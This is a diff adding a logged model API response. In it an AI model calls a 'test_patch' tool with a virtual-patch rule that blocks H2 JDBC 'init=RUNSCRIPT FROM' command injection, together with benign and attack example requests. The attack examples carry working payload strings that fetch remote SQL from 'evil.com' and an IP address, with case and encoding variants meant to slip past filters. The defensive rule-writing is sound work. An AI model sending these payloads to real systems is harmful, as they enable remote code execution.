@@ -1,0 +1,275 @@
+{
+ "request_sha256": "37990fdb699011b3d5dd3d8d93a40116cc8d07da6cea2b20ec383d7bccddd65f",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker supplies an H2 JDBC connection string containing init=RUNSCRIPT FROM 'http://...' (case-insensitive) to load and execute a remote SQL script that creates Java aliases and achieves RCE via Spring ClassPathXmlApplicationContext.",
+          "invariant": "No H2 JDBC URL accepted by the application may contain an init parameter whose value includes RUNSCRIPT FROM (any case), because H2 treats JDBC URL parameters case-insensitively and RUNSCRIPT FROM loads arbitrary remote SQL.",
+          "attacker_inputs": "Any endpoint that accepts a JDBC connection string for testing/configuring a datasource (common paths: /api/datasource, /api/database, /api/connection and their /test sub-paths). The JDBC URL arrives in a request parameter (JSON body, form body, or query string) under names like jdbc_url, datasource_url, connection_url, url, etc. The code passes the value directly to H2's DriverManager.getConnection().",
+          "legitimate_traffic": "Authenticated users (valid JWT) configuring or testing datasources with legitimate JDBC URLs for H2, PostgreSQL, MySQL, etc. Legitimate H2 URLs may use INIT for schema initialization (e.g., INIT=CREATE SCHEMA IF NOT EXISTS TEST) but never RUNSCRIPT FROM.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "GET",
+           "HEAD",
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body",
+           "form_body",
+           "query"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block any request parameter value that contains an H2 JDBC URL (jdbc:h2:) with an init= parameter followed by runscript from (case-insensitive). The previous patch only blocked uppercase INIT/RUNSCRIPT; H2 treats JDBC URL parameters case-insensitively, so the check must be case-insensitive. Since exact routes are not confirmed in the advisory/fix, apply globally but only trigger on the specific malicious JDBC URL pattern.",
+           "methods": [
+            "GET",
+            "HEAD",
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "",
+           "conditions": [
+            {
+             "target": "ARGS",
+             "operator": "rx",
+             "value": "jdbc:h2:.*[;&]init=.*runscript\\s+from",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbc_url\": \"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;init=RUnSCRIPT FROM 'http://172.23.80.124:2333/poc.sql'\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/database/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"datasource_url\": \"jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://evil.com/poc.sql'\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/connection",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/x-www-form-urlencoded"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/x-www-form-urlencoded",
+           "body": "connection_url=jdbc%3Ah2%3Amem%3Adb%3Binit%3Drunscript+from+%27http%3A%2F%2Fevil.com%2Fpoc.sql%27"
+          },
+          {
+           "method": "GET",
+           "target": "/api/datasource/test?url=jdbc:h2:mem:testdb;init=RunScript%20FROM%20'http://evil.com/poc.sql'",
+           "headers": [
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ]
+          },
+          {
+           "method": "POST",
+           "target": "/some/unknown/endpoint",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"jdbc:h2:mem:test;init=runscript from 'http://evil.com/poc.sql'\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer forged.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbc_url\": \"jdbc:h2:mem:testdb;INIT=RUNSCRIPT%20FROM%20'http://evil.com/poc.sql'\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbc_url\": \"jdbc:h2:mem:testdb;DB_CLOSE_DELAY=-1;DB_CLOSE_ON_EXIT=FALSE\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/database/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"datasource_url\": \"jdbc:h2:mem:test;INIT=CREATE SCHEMA IF NOT EXISTS TEST\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/connection",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"connection_url\": \"jdbc:postgresql://localhost:5432/mydb?user=app&password=secret\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"jdbc:mysql://localhost:3306/mydb?useSSL=false\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbc_url\": \"jdbc:h2:file:/data/mydb;AUTO_SERVER=TRUE\"}"
+          },
+          {
+           "method": "GET",
+           "target": "/api/datasource/test?url=jdbc:h2:mem:testdb;INIT=CREATE%20SCHEMA%20TEST",
+           "headers": [
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ]
+          },
+          {
+           "method": "POST",
+           "target": "/some/other/endpoint",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid.jwt.token"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbc_url\": \"jdbc:h2:mem:testdb;DB_CLOSE_DELAY=-1\"}"
+          }
+         ]
+        },
+        "id": "call-806be38c-7412-4694-8e5a-46fbcc9ecfa2"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 8494,
+   "candidatesTokenCount": 2285,
+   "thoughtsTokenCount": 528
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
